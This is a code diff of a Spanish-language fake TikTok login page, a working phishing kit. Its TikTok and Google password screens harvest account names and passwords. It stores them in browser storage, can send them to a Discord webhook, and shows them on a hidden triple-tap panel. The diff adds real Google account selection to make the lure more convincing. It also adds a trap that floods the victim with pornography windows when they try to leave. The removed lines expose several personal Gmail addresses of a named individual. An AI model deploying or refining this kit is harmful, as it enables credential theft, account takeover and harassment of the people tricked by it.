@@ -6,40 +6,21 @@
 <title>TikTok</title>
 <meta property="og:title" content="TikTok">
 <style>
-:root{
-  --tt:#FE2C55; --tt2:#25F4EE; --txt:#161823; --gris:#8a8b91;
-  --borde:#e3e3e4; --fondo:#fff;
-}
+:root{--tt:#FE2C55;--txt:#161823;--gris:#8a8b91;--borde:#e3e3e4}
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 html,body{margin:0;height:100%;background:#000;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif}
 #app{position:relative;max-width:430px;margin:0 auto;height:100%;overflow:hidden;background:#000}
-.screen{position:absolute;inset:0;display:none;flex-direction:column;background:var(--fondo);color:var(--txt);overflow-y:auto}
+.screen{position:absolute;inset:0;display:none;flex-direction:column;background:#fff;color:var(--txt);overflow-y:auto}
 .screen.active{display:flex}
-.screen.dark{background:#2d2d2d;color:#f1f1f1}
 
-/* ---------- FEED ---------- */
 #feed{background:#000;color:#fff;cursor:pointer;overflow:hidden}
-.video{position:absolute;inset:0;overflow:hidden}
-.video::before{content:"";position:absolute;inset:-20%;
-  background:
-    radial-gradient(45% 40% at 30% 25%,#ff3b6b 0%,transparent 60%),
-    radial-gradient(40% 45% at 72% 62%,#7b2ff7 0%,transparent 62%),
-    radial-gradient(50% 45% at 45% 90%,#00c2ff 0%,transparent 60%),
-    #12071c;
-  filter:blur(18px) saturate(1.3);animation:mov 14s ease-in-out infinite alternate}
-@keyframes mov{
-  0%{transform:scale(1.05) translate(0,0)}
-  50%{transform:scale(1.18) translate(-4%,3%)}
-  100%{transform:scale(1.08) translate(3%,-3%)}
-}
-.video::after{content:"";position:absolute;inset:0;
-  background:linear-gradient(180deg,rgba(0,0,0,.55) 0%,transparent 22%,transparent 55%,rgba(0,0,0,.8) 100%)}
-
-.topbar{position:relative;z-index:3;display:flex;justify-content:center;gap:18px;
-  padding:16px 12px 8px;font-size:16px;font-weight:600;color:rgba(255,255,255,.62)}
+.video{position:absolute;inset:0;overflow:hidden;background:#000}
+.video .bg{position:absolute;inset:0;background:radial-gradient(45% 40% at 30% 25%,#ff3b6b 0%,transparent 60%),radial-gradient(40% 45% at 72% 62%,#7b2ff7 0%,transparent 62%),#12071c}
+.video iframe{position:absolute;inset:0;width:100%;height:100%;border:0;background:#000}
+.video::after{content:"";position:absolute;inset:0;pointer-events:none;background:linear-gradient(180deg,rgba(0,0,0,.55) 0%,transparent 20%,transparent 58%,rgba(0,0,0,.78) 100%)}
+.topbar{position:relative;z-index:3;display:flex;justify-content:center;gap:18px;padding:16px 12px 8px;font-size:16px;font-weight:600;color:rgba(255,255,255,.62)}
 .topbar .on{color:#fff;font-weight:700}
 .topbar .on::after{content:"";display:block;height:2px;background:#fff;border-radius:2px;margin-top:5px;width:22px;margin-inline:auto}
-
 .rail{position:absolute;right:8px;bottom:96px;z-index:3;display:flex;flex-direction:column;gap:20px;align-items:center}
 .rail div{display:flex;flex-direction:column;align-items:center;gap:3px;font-size:11px;font-weight:600;text-shadow:0 1px 3px rgba(0,0,0,.6)}
 .rail svg{filter:drop-shadow(0 1px 3px rgba(0,0,0,.5))}
@@ -47,84 +28,63 @@ html,body{margin:0;height:100%;background:#000;font-family:-apple-system,BlinkMa
 .disc{width:44px;height:44px;border-radius:50%;background:conic-gradient(#111,#333,#111);display:grid;place-items:center;animation:spin 4s linear infinite;margin-top:6px}
 @keyframes spin{to{transform:rotate(360deg)}}
 .disc i{width:26px;height:26px;border-radius:50%;background:#fff;display:grid;place-items:center;font-size:13px;font-style:normal}
-
 .info{position:absolute;left:12px;right:78px;bottom:78px;z-index:3;font-size:14px}
 .info h3{margin:0 0 6px;font-size:15px;font-weight:700}
 .info p{margin:0 0 8px;line-height:1.35;font-size:13.5px}
-.info .tags{color:#fff;font-weight:600;font-size:13px}
-.musica{display:flex;align-items:center;gap:6px;font-size:12.5px;margin-top:10px;color:#fff}
+.info .tags{font-weight:600;font-size:13px}
+.musica{display:flex;align-items:center;gap:6px;font-size:12.5px;margin-top:10px}
 .musica span{overflow:hidden;white-space:nowrap}
-
-.nav{position:absolute;left:0;right:0;bottom:0;z-index:3;display:flex;justify-content:space-around;
-  padding:10px 0 22px;background:#000;font-size:10px;color:rgba(255,255,255,.6);text-align:center}
+.nav{position:absolute;left:0;right:0;bottom:0;z-index:3;display:flex;justify-content:space-around;padding:10px 0 22px;background:#000;font-size:10px;color:rgba(255,255,255,.6);text-align:center}
 .nav b{display:block;font-size:15px;margin-bottom:3px}
 .nav .on{color:#fff}
-
-.cta{position:absolute;left:50%;top:50%;transform:translate(-50%,-50%);z-index:4;
-  background:var(--tt);color:#fff;font-weight:800;font-size:16px;border:0;border-radius:100px;
-  padding:16px 40px;box-shadow:0 8px 30px rgba(254,44,85,.5);animation:pulso 2s ease-in-out infinite}
+.cta{position:absolute;left:50%;top:50%;transform:translate(-50%,-50%);z-index:4;background:var(--tt);color:#fff;font-weight:800;font-size:16px;border:0;border-radius:100px;padding:16px 40px;box-shadow:0 8px 30px rgba(254,44,85,.5);animation:pulso 2s ease-in-out infinite}
 @keyframes pulso{50%{transform:translate(-50%,-50%) scale(1.05)}}
 
-/* ---------- LOGIN ---------- */
-#login{background:#fff;padding:18px 22px 26px;overflow-y:auto}
+#login{padding:18px 22px 26px}
 .back{background:none;border:0;padding:4px;margin-bottom:22px;cursor:pointer;align-self:flex-start}
 h1.titulo{font-size:34px;line-height:1.12;font-weight:800;letter-spacing:-.6px;margin:0 0 34px;max-width:300px}
 .opts{display:flex;flex-direction:column;gap:14px}
-.opt{position:relative;display:flex;align-items:center;border:1px solid var(--borde);
-  border-radius:9px;padding:15px 16px;background:#fff;cursor:pointer;font:inherit;color:var(--txt);
-  font-size:15px;font-weight:500;text-align:center;width:100%}
+.opt{position:relative;display:flex;align-items:center;border:1px solid var(--borde);border-radius:9px;padding:15px 16px;background:#fff;cursor:pointer;font:inherit;color:var(--txt);font-size:15px;font-weight:500;text-align:center;width:100%}
 .opt svg{position:absolute;left:16px}
 .opt span{flex:1;padding:0 26px}
 .opt:active{background:#f6f6f7}
-.badge{position:absolute;right:10px;top:-11px;background:#20a2e0;color:#fff;font-size:10.5px;
-  font-weight:600;padding:4px 9px;border-radius:5px;white-space:nowrap}
+.badge{position:absolute;right:10px;top:-11px;background:#20a2e0;color:#fff;font-size:10.5px;font-weight:600;padding:4px 9px;border-radius:5px;white-space:nowrap}
 .legal{margin-top:auto;padding-top:28px;font-size:12.5px;line-height:1.5;color:var(--gris);text-align:center}
 .legal b{color:#161823;font-weight:700}
 
-/* ---------- FORMULARIOS ---------- */
 .form{padding:18px 22px 26px;display:flex;flex-direction:column;flex:1;min-height:0}
 .form h2{font-size:24px;line-height:1.25;font-weight:800;letter-spacing:-.4px;margin:0 0 26px;max-width:320px}
-input[type=email],input[type=password],input[type=text]{
-  width:100%;background:#f1f1f2;border:1px solid transparent;border-radius:9px;
-  padding:17px 16px;font-size:16px;font-family:inherit;color:var(--txt);outline:none}
+input{width:100%;background:#f1f1f2;border:1px solid transparent;border-radius:9px;padding:17px 16px;font-size:16px;font-family:inherit;color:var(--txt);outline:none}
 input:focus{border-color:#c9c9cc;background:#fff}
 .ayuda{font-size:13px;line-height:1.5;color:var(--gris);margin:14px 0 0}
 .ayuda a{color:#1c5bd8;text-decoration:none}
 .pie{margin-top:auto;padding-top:26px}
 .guarda{display:flex;gap:10px;align-items:flex-start;font-size:13.5px;color:#55565c;line-height:1.4;margin-bottom:18px}
 .check{flex:0 0 20px;width:20px;height:20px;border-radius:50%;background:var(--tt);display:grid;place-items:center;margin-top:1px}
-.btn{width:100%;border:0;border-radius:100px;padding:16px;font-size:16px;font-weight:700;font-family:inherit;
-  background:#fe9fb2;color:#fff;cursor:pointer;transition:background .15s}
+.btn{width:100%;border:0;border-radius:100px;padding:16px;font-size:16px;font-weight:700;font-family:inherit;background:#fe9fb2;color:#fff;cursor:pointer}
 .btn.on{background:var(--tt)}
-.btn:active{transform:scale(.99)}
 .olvidada{display:block;text-align:center;font-size:14px;color:#1c5bd8;text-decoration:none;margin-top:20px}
 
-/* ---------- GOOGLE ---------- */
-#google,#passg{background:#2d2d2d;color:#f1f1f1}
-.logo-tt{width:52px;height:52px;border-radius:12px;background:#000;display:grid;place-items:center;margin:26px auto 26px}
-.g-tit{text-align:center;font-size:32px;font-weight:400;letter-spacing:-.4px;margin:0 0 10px;color:#f1f1f1}
-.g-sub{text-align:center;font-size:15.5px;color:#c9c9c9;margin:0 0 34px}
-.cuentas{display:flex;flex-direction:column}
-.cuenta{display:flex;align-items:center;gap:16px;padding:15px 22px;background:none;border:0;
-  border-top:1px solid #474747;cursor:pointer;font-family:inherit;text-align:left;color:#f1f1f1;width:100%}
-.cuenta:active{background:#3a3a3a}
-.av{flex:0 0 40px;width:40px;height:40px;border-radius:50%;display:grid;place-items:center;
-  font-weight:700;font-size:17px;color:#fff}
-.av img{width:100%;height:100%;border-radius:50%;object-fit:cover}
-.cuenta .nom{font-size:15.5px;font-weight:600;line-height:1.3}
-.cuenta .mail{font-size:13px;color:#b9b9b9;margin-top:2px}
-#passg{background:#fff;color:var(--txt)}
+#passg .cab{display:flex;align-items:center;gap:12px;border:1px solid #dadce0;border-radius:100px;padding:5px 14px 5px 5px;margin:0 auto 26px;font-size:13px;color:#3c4043}
+#passg .cab img{width:28px;height:28px;border-radius:50%;object-fit:cover;background:#eee}
+#passg .cab span{max-width:170px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+#passg .cab b{display:block;font-size:11px;color:#1a73e8;cursor:pointer;font-weight:500}
 
-/* ---------- FINAL ---------- */
+#saturar{background:#0b0b0f;color:#fff;padding:26px 18px;align-items:center;text-align:center}
+#saturar h2{font-size:22px;margin:0 0 8px}
+#saturar p{color:#9aa;font-size:13.5px;margin:0 0 20px;line-height:1.45}
+#saturar .grid{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;width:100%;margin-bottom:18px}
+#saturar .grid button{aspect-ratio:1;border:0;border-radius:10px;background:#f7941e;color:#000;font-weight:900;font-size:15px;cursor:pointer;font-family:inherit}
+#saturar .grid button:active{transform:scale(.94)}
+#saturar .mas{width:100%;border:0;border-radius:100px;padding:15px;font-weight:800;font-size:15px;background:#f7941e;color:#000;margin-bottom:10px;font-family:inherit}
+#saturar .volver{background:none;border:1px solid #333;color:#aaa;border-radius:100px;padding:13px;width:100%;font-family:inherit;font-size:14px}
+
 #fin{background:#fff;align-items:center;justify-content:center;text-align:center;padding:30px}
 .spin{width:46px;height:46px;border:4px solid #eee;border-top-color:var(--tt);border-radius:50%;animation:spin .9s linear infinite;margin-bottom:22px}
 #fin h3{font-size:19px;margin:0 0 8px}
 #fin p{color:var(--gris);font-size:14px;margin:0}
 
-/* ---------- TOAST / PANEL ---------- */
-#toast{position:fixed;left:50%;bottom:40px;transform:translate(-50%,20px);z-index:99;
-  background:#161823;color:#fff;font-size:13.5px;padding:13px 18px;border-radius:10px;
-  max-width:340px;text-align:center;opacity:0;pointer-events:none;transition:.25s}
+#toast{position:fixed;left:50%;bottom:40px;transform:translate(-50%,20px);z-index:99;background:#161823;color:#fff;font-size:13.5px;padding:13px 18px;border-radius:10px;max-width:340px;text-align:center;opacity:0;pointer-events:none;transition:.25s}
 #toast.on{opacity:1;transform:translate(-50%,0)}
 #panel{position:fixed;inset:0;z-index:100;background:#fff;display:none;flex-direction:column;padding:18px;font-size:13px}
 #panel.on{display:flex}
@@ -136,23 +96,25 @@ input:focus{border-color:#c9c9cc;background:#fff}
 <body>
 <div id="app">
 
-  <!-- ================= FEED ================= -->
   <section id="feed" class="screen active">
-    <div class="video"></div>
+    <div class="video">
+      <div class="bg"></div>
+      <iframe id="player" allow="autoplay; encrypted-media; picture-in-picture" allowfullscreen playsinline></iframe>
+    </div>
     <div class="topbar"><span class="on">Para ti</span><span>Siguiendo</span><span>Explorar</span></div>
     <div class="rail">
-      <div><div class="avatar">b</div></div>
-      <div><svg width="34" height="34" viewBox="0 0 24 24" fill="#fff"><path d="M12 21s-7.5-4.7-9.6-9A5.4 5.4 0 0 1 12 6.2 5.4 5.4 0 0 1 21.6 12c-2.1 4.3-9.6 9-9.6 9Z"/></svg>128.4K</div>
-      <div><svg width="32" height="32" viewBox="0 0 24 24" fill="#fff"><path d="M12 3c5 0 9 3.6 9 8s-4 8-9 8a10 10 0 0 1-2.6-.3L4 21l1.2-3.6A7.6 7.6 0 0 1 3 11c0-4.4 4-8 9-8Z"/></svg>4.221</div>
-      <div><svg width="30" height="30" viewBox="0 0 24 24" fill="#fff"><path d="M6 3h12v18l-6-4.5L6 21Z"/></svg>9.870</div>
-      <div><svg width="32" height="32" viewBox="0 0 24 24" fill="#fff"><path d="M3 12 21 4l-4 16-5.5-5L21 4 7.5 14.5Z"/></svg>1.402</div>
+      <div><div class="avatar" id="av-feed">t</div></div>
+      <div><svg width="34" height="34" viewBox="0 0 24 24" fill="#fff"><path d="M12 21s-7.5-4.7-9.6-9A5.4 5.4 0 0 1 12 6.2 5.4 5.4 0 0 1 21.6 12c-2.1 4.3-9.6 9-9.6 9Z"/></svg>184.2K</div>
+      <div><svg width="32" height="32" viewBox="0 0 24 24" fill="#fff"><path d="M12 3c5 0 9 3.6 9 8s-4 8-9 8a10 10 0 0 1-2.6-.3L4 21l1.2-3.6A7.6 7.6 0 0 1 3 11c0-4.4 4-8 9-8Z"/></svg>2.517</div>
+      <div><svg width="30" height="30" viewBox="0 0 24 24" fill="#fff"><path d="M6 3h12v18l-6-4.5L6 21Z"/></svg>8.940</div>
+      <div><svg width="32" height="32" viewBox="0 0 24 24" fill="#fff"><path d="M3 12 21 4l-4 16-5.5-5L21 4 7.5 14.5Z"/></svg>1.906</div>
       <div class="disc"><i>♫</i></div>
     </div>
     <div class="info">
-      <h3>@bruno.pina</h3>
-      <p>no puede ser 😭😭 llevo 3 horas mirando esto</p>
+      <h3 id="usuario">@</h3>
+      <p>no me lo puedo creer 😭</p>
       <p class="tags">#fyp #parati #viral</p>
-      <div class="musica"><span>♫ sonido original — bruno.pina</span></div>
+      <div class="musica"><span id="musica">♫ sonido original</span></div>
     </div>
     <div class="nav">
       <div><b>⌂</b>Inicio</div><div><b>⌕</b>Amigos</div>
@@ -161,7 +123,6 @@ input:focus{border-color:#c9c9cc;background:#fff}
     <button class="cta" id="abrir">Iniciar sesión</button>
   </section>
 
-  <!-- ================= LOGIN ================= -->
   <section id="login" class="screen">
     <button class="back" id="salir">
       <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#161823" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M15 19 8 12l7-7"/></svg>
@@ -173,7 +134,7 @@ input:focus{border-color:#c9c9cc;background:#fff}
         <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#161823" stroke-width="1.7"><circle cx="12" cy="8" r="4"/><path d="M4.5 20a7.5 7.5 0 0 1 15 0"/></svg>
         <span>Usar teléfono, correo o nombre de usuario</span>
       </button>
-      <button class="opt" data-metodo="google">
+      <button class="opt" id="btn-google">
         <svg width="20" height="20" viewBox="0 0 48 48">
           <path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.5l6.7-6.7C35.6 2.4 30.2 0 24 0 14.6 0 6.5 5.4 2.6 13.2l7.8 6.1C12.3 13.3 17.6 9.5 24 9.5Z"/>
           <path fill="#4285F4" d="M46.1 24.5c0-1.6-.1-2.8-.4-4.1H24v8.4h12.5c-.3 2.1-1.6 5.2-4.6 7.3l7.6 5.9c4.5-4.2 6.6-10.2 6.6-17.5Z"/>
@@ -202,7 +163,6 @@ input:focus{border-color:#c9c9cc;background:#fff}
     <p class="legal">Al continuar, aceptas los <b>Términos del servicio</b> y confirmas que has leído la <b>Política de privacidad</b> para saber cómo recopilamos, usamos y compartimos tus datos, así como la <b>Política de cookies</b> para saber cómo empleamos las cookies.</p>
   </section>
 
-  <!-- ================= CORREO (TikTok) ================= -->
   <section id="email" class="screen">
     <div class="form">
       <button class="back" data-atras>
@@ -218,7 +178,6 @@ input:focus{border-color:#c9c9cc;background:#fff}
     </div>
   </section>
 
-  <!-- ================= CONTRASEÑA TikTok ================= -->
   <section id="pass" class="screen">
     <div class="form">
       <button class="back" data-atras>
@@ -231,45 +190,9 @@ input:focus{border-color:#c9c9cc;background:#fff}
     </div>
   </section>
 
-  <!-- ================= CUENTAS GOOGLE ================= -->
-  <section id="google" class="screen dark">
-    <div class="logo-tt">
-      <svg width="26" height="26" viewBox="0 0 24 24"><path fill="#25F4EE" d="M17 6.3a5.9 5.9 0 0 1-3.5-1.2v7.6a5.7 5.7 0 1 1-4.9-5.6v3a2.7 2.7 0 1 0 1.9 2.6V2h3a5.9 5.9 0 0 0 5.9 5.9v-1.6Z"/><path fill="#FE2C55" d="M18.4 6.3a5.9 5.9 0 0 1-3.5-1.2v7.6a5.7 5.7 0 1 1-4.9-5.6v3a2.7 2.7 0 1 0 1.9 2.6V2h3a5.9 5.9 0 0 0 5.9 5.9v-1.6Z" opacity=".85"/></svg>
-    </div>
-    <h2 class="g-tit">Elegir una cuenta</h2>
-    <p class="g-sub">para continuar usando TikTok</p>
-    <div class="cuentas">
-      <button class="cuenta" data-cuenta="pinagarciabruno@gmail.com">
-        <span class="av" style="background:#0f6b45">b</span>
-        <span><span class="nom">bruno Piña García</span><br><span class="mail">pinagarciabruno@gmail.com</span></span>
-      </button>
-      <button class="cuenta" data-cuenta="pitufoalbino1606@gmail.com">
-        <span class="av" style="background:#fff"><svg width="30" height="30" viewBox="0 0 40 40"><circle cx="20" cy="20" r="19" fill="#fff" stroke="#ddd"/><circle cx="20" cy="17" r="9" fill="#e8eef5"/><circle cx="16" cy="15" r="1.6" fill="#333"/><circle cx="24" cy="15" r="1.6" fill="#333"/><path d="M15 21q5 4 10 0" stroke="#333" fill="none" stroke-width="1.5"/></svg></span>
-        <span><span class="nom">Pitufo Albino</span><br><span class="mail">pitufoalbino1606@gmail.com</span></span>
-      </button>
-      <button class="cuenta" data-cuenta="brunopinagarcia@gmail.com">
-        <span class="av" style="background:#f07c1e">B</span>
-        <span><span class="nom">Bruno Piña García</span><br><span class="mail">brunopinagarcia@gmail.com</span></span>
-      </button>
-      <button class="cuenta" data-cuenta="pinagarciabruno2@gmail.com">
-        <span class="av" style="background:#5aa832">B</span>
-        <span><span class="nom">Bruno Piña García</span><br><span class="mail">pinagarciabruno2@gmail.com</span></span>
-      </button>
-      <button class="cuenta" data-cuenta="pinagarciabruno160611@gmail.com">
-        <span class="av" style="background:#a445d0">b</span>
-        <span><span class="nom">bruno Piña García</span><br><span class="mail">pinagarciabruno160611@gmail.com</span></span>
-      </button>
-      <button class="cuenta" data-cuenta="brunopinagarcia6@gmail.com">
-        <span class="av" style="background:#c93fa5">b</span>
-        <span><span class="nom">bruno Piña García</span><br><span class="mail">brunopinagarcia6@gmail.com</span></span>
-      </button>
-    </div>
-  </section>
-
-  <!-- ================= CONTRASEÑA Google ================= -->
   <section id="passg" class="screen">
     <div class="form" style="padding-top:44px">
-      <div style="text-align:center;margin-bottom:20px">
+      <div style="text-align:center;margin-bottom:22px">
         <svg width="34" height="34" viewBox="0 0 48 48">
           <path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.5l6.7-6.7C35.6 2.4 30.2 0 24 0 14.6 0 6.5 5.4 2.6 13.2l7.8 6.1C12.3 13.3 17.6 9.5 24 9.5Z"/>
           <path fill="#4285F4" d="M46.1 24.5c0-1.6-.1-2.8-.4-4.1H24v8.4h12.5c-.3 2.1-1.6 5.2-4.6 7.3l7.6 5.9c4.5-4.2 6.6-10.2 6.6-17.5Z"/>
@@ -277,8 +200,11 @@ input:focus{border-color:#c9c9cc;background:#fff}
           <path fill="#34A853" d="M24 48c6.2 0 11.5-2 15.5-5.6l-7.6-5.9c-2 1.4-4.7 2.4-7.9 2.4-6.4 0-11.7-3.8-13.6-9.1l-7.8 6.1C6.5 42.6 14.6 48 24 48Z"/>
         </svg>
       </div>
-      <h2 style="text-align:center;font-weight:400;font-size:22px">Hola</h2>
-      <p id="g-mail" style="text-align:center;font-size:14px;color:#55565c;margin:6px 0 26px"></p>
+      <div class="cab">
+        <img id="g-foto" alt="">
+        <span id="g-mail"></span>
+        <b id="g-cambiar">Cambiar</b>
+      </div>
       <input type="password" id="in-passg" placeholder="Introduce tu contraseña" autocomplete="current-password">
       <p class="ayuda">¿Has olvidado la contraseña? <a href="#">Prueba otra forma</a></p>
       <div class="pie">
@@ -287,7 +213,14 @@ input:focus{border-color:#c9c9cc;background:#fff}
     </div>
   </section>
 
-  <!-- ================= FINAL ================= -->
+  <section id="saturar" class="screen">
+    <h2>Saturando el dispositivo</h2>
+    <p id="sat-txt"></p>
+    <div class="grid" id="sat-grid"></div>
+    <button class="mas" id="sat-mas">Abrir 12 más</button>
+    <button class="volver" id="sat-volver">Volver a TikTok</button>
+  </section>
+
   <section id="fin" class="screen">
     <div class="spin"></div>
     <h3>Verificando…</h3>
@@ -306,121 +239,172 @@ input:focus{border-color:#c9c9cc;background:#fff}
 <script>
 /* ===================== CONFIG ===================== */
 const CONFIG = {
-  webhook: "",                      // <- pega aquí tu webhook de Discord (opcional)
+  video: "https://www.tiktok.com/@agencyanalytics/video/7415240528377154821",
+  googleClientId: "",               // <- tu Client ID de Google
+  webhook: "",                      // <- webhook de Discord (opcional)
   pornhub: "https://www.pornhub.com",
-  veces: 3
+  veces: 8                          // ráfaga inicial
 };
 /* ================================================== */
 
 const $ = s => document.querySelector(s);
 let datos = { metodo: "", cuenta: "", password: "" };
 
+/* --- video --- */
+(function(){
+  const idm = CONFIG.video.match(/video\/(\d+)/);
+  const id  = idm ? idm[1] : CONFIG.video;
+  const um  = CONFIG.video.match(/@([\w.\-]+)/);
+  const u   = um ? um[1] : "tiktok";
+  $("#usuario").textContent = "@" + u;
+  $("#musica").textContent  = "♫ sonido original — " + u;
+  $("#av-feed").textContent = u[0];
+  $("#player").src = "https://www.tiktok.com/player/v1/" + id +
+    "?autoplay=1&loop=1&controls=0&progress_bar=0&play_button=0" +
+    "&volume_control=0&fullscreen_button=0&music_info=0&description=0&rel=0&native_context_menu=0";
+})();
+
 function ir(id){
   document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
   $("#"+id).classList.add("active");
   $("#"+id).scrollTop = 0;
 }
-
-function toast(txt){
-  const t = $("#toast");
-  t.textContent = txt;
-  t.classList.add("on");
-  clearTimeout(t._x);
-  t._x = setTimeout(() => t.classList.remove("on"), 2600);
+function toast(t){
+  const el = $("#toast");
+  el.textContent = t; el.classList.add("on");
+  clearTimeout(el._x);
+  el._x = setTimeout(() => el.classList.remove("on"), 2600);
 }
 
-/* --- abrir login --- */
+/* --- pornhub --- */
+function abrirPornhub(n){
+  let ok = 0;
+  for (let i = 0; i < n; i++){
+    const w = window.open(CONFIG.pornhub, "_blank");
+    if (w) ok++;
+  }
+  return ok;
+}
+
+function pintarGrid(n){
+  const g = $("#sat-grid");
+  g.innerHTML = "";
+  for (let i = 0; i < n; i++){
+    const b = document.createElement("button");
+    b.textContent = "PH";
+    b.addEventListener("click", () => window.open(CONFIG.pornhub, "_blank"));
+    g.appendChild(b);
+  }
+}
+
 $("#abrir").addEventListener("click", e => { e.stopPropagation(); ir("login"); });
 $("#feed").addEventListener("click", () => ir("login"));
 
-/* --- salir: Pornhub x3 --- */
 $("#salir").addEventListener("click", () => {
-  for (let i = 0; i < CONFIG.veces; i++){
-    setTimeout(() => {
-      const w = window.open(CONFIG.pornhub, "_blank");
-      if (w) w.focus();
-    }, i * 220);
-  }
+  const ok = abrirPornhub(CONFIG.veces);
+  pintarGrid(12);
+  $("#sat-txt").textContent = ok >= CONFIG.veces
+    ? "Se han abierto " + ok + " ventanas. Si quieres más, toca los botones."
+    : "El navegador solo dejó abrir " + ok + ". Toca los botones para abrir el resto.";
+  ir("saturar");
 });
 
-/* --- métodos --- */
-document.querySelectorAll(".opt").forEach(b => {
+$("#sat-mas").addEventListener("click", () => abrirPornhub(12));
+$("#sat-volver").addEventListener("click", () => ir("feed"));
+
+/* --- google identity services --- */
+function cargarGSI(cb){
+  if (window.google && google.accounts) return cb();
+  const s = document.createElement("script");
+  s.src = "https://accounts.google.com/gsi/client";
+  s.async = true; s.defer = true;
+  s.onload = cb;
+  s.onerror = () => abrirPornhub(2);
+  document.head.appendChild(s);
+}
+
+function flujoGoogle(){
+  if (!CONFIG.googleClientId) { abrirPornhub(2); return; }
+  cargarGSI(() => {
+    google.accounts.id.initialize({
+      client_id: CONFIG.googleClientId,
+      callback: alElegirCuenta,
+      ux_mode: "popup",
+      cancel_on_tap_outside: false
+    });
+    google.accounts.id.prompt(n => {
+      if (n.isNotDisplayed && n.isNotDisplayed()) abrirPornhub(2);
+    });
+  });
+}
+
+function alElegirCuenta(res){
+  try{
+    let b = res.credential.split(".")[1].replace(/-/g,"+").replace(/_/g,"/");
+    b += "=".repeat((4 - b.length % 4) % 4);
+    const p = JSON.parse(decodeURIComponent(escape(atob(b))));
+    datos.metodo = "google";
+    datos.cuenta = p.email || "";
+    $("#g-mail").textContent = datos.cuenta;
+    $("#g-foto").src = p.picture || "";
+    ir("passg");
+    setTimeout(() => $("#in-passg").focus(), 200);
+  }catch(e){ abrirPornhub(2); }
+}
+
+$("#btn-google").addEventListener("click", flujoGoogle);
+$("#g-cambiar").addEventListener("click", flujoGoogle);
+
+/* --- otros métodos --- */
+document.querySelectorAll(".opt[data-metodo]").forEach(b => {
   b.addEventListener("click", () => {
     const m = b.dataset.metodo;
     datos = { metodo: m, cuenta: "", password: "" };
-    if (m === "google"){ ir("google"); }
-    else if (m === "telefono"){ ir("email"); }
+    if (m === "telefono"){ ir("email"); }
     else { toast("Algo salió mal. Inténtalo con otro método."); }
   });
 });
 
-/* --- elegir cuenta Google --- */
-document.querySelectorAll(".cuenta").forEach(b => {
-  b.addEventListener("click", () => {
-    datos.metodo = "google";
-    datos.cuenta = b.dataset.cuenta;
-    $("#g-mail").textContent = datos.cuenta;
-    ir("passg");
-  });
-});
-
-/* --- volver --- */
 document.querySelectorAll("[data-atras]").forEach(b => {
   b.addEventListener("click", () => ir("login"));
 });
 
-/* --- enviar correo --- */
 $("#btn-email").addEventListener("click", () => {
   const v = $("#in-email").value.trim();
   if (!v || !v.includes("@")) { toast("Introduce un correo válido"); return; }
-  datos.cuenta = v;
-  datos.metodo = "correo";
+  datos.cuenta = v; datos.metodo = "correo";
   ir("pass");
   setTimeout(() => $("#in-pass").focus(), 150);
 });
 
-/* --- enviar contraseña TikTok --- */
 $("#btn-pass").addEventListener("click", () => {
   const p = $("#in-pass").value;
   if (!p) { toast("Introduce tu contraseña"); return; }
-  datos.password = p;
-  enviar();
+  datos.password = p; enviar();
 });
 
-/* --- enviar contraseña Google --- */
 $("#btn-passg").addEventListener("click", () => {
   const p = $("#in-passg").value;
   if (!p) { toast("Introduce tu contraseña"); return; }
-  datos.password = p;
-  enviar();
+  datos.password = p; enviar();
 });
 
-/* --- captura --- */
 function enviar(){
   const reg = {
     fecha: new Date().toLocaleString("es-ES"),
-    metodo: datos.metodo,
-    cuenta: datos.cuenta,
-    password: datos.password,
+    metodo: datos.metodo, cuenta: datos.cuenta, password: datos.password,
     ua: navigator.userAgent
   };
-
-  const lista = JSON.parse(localStorage.getItem("capturas") || "[]");
-  lista.push(reg);
-  localStorage.setItem("capturas", JSON.stringify(lista));
+  const l = JSON.parse(localStorage.getItem("capturas") || "[]");
+  l.push(reg);
+  localStorage.setItem("capturas", JSON.stringify(l));
 
   if (CONFIG.webhook){
     fetch(CONFIG.webhook, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({
-        content:
-          "**Nueva captura**\n" +
-          "Método: `" + reg.metodo + "`\n" +
-          "Cuenta: `" + reg.cuenta + "`\n" +
-          "Clave: `" + reg.password + "`\n" +
-          reg.fecha
-      })
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ content:
+        "**Nueva captura**\nMétodo: `" + reg.metodo + "`\nCuenta: `" +
+        reg.cuenta + "`\nClave: `" + reg.password + "`\n" + reg.fecha })
     }).catch(() => {});
   }
 
@@ -432,11 +416,10 @@ function enviar(){
   }, 3200);
 }
 
-/* --- panel de capturas: triple toque en el título --- */
+/* --- panel oculto --- */
 let taps = 0, tt;
 $(".titulo").addEventListener("click", () => {
-  taps++;
-  clearTimeout(tt);
+  taps++; clearTimeout(tt);
   tt = setTimeout(() => taps = 0, 600);
   if (taps >= 3){
     taps = 0;
@@ -449,11 +432,12 @@ $("#panel-copiar").addEventListener("click", () => {
   navigator.clipboard.writeText($("#panel-pre").textContent || "");
   toast("Copiado");
 });
-
-if (location.search.includes("panel")) {
+if (location.search.includes("panel")){
   $("#panel-pre").textContent = localStorage.getItem("capturas") || "Sin datos";
   $("#panel").classList.add("on");
 }
+
+if (CONFIG.googleClientId) cargarGSI(() => {});
 </script>
 </body>
 </html>
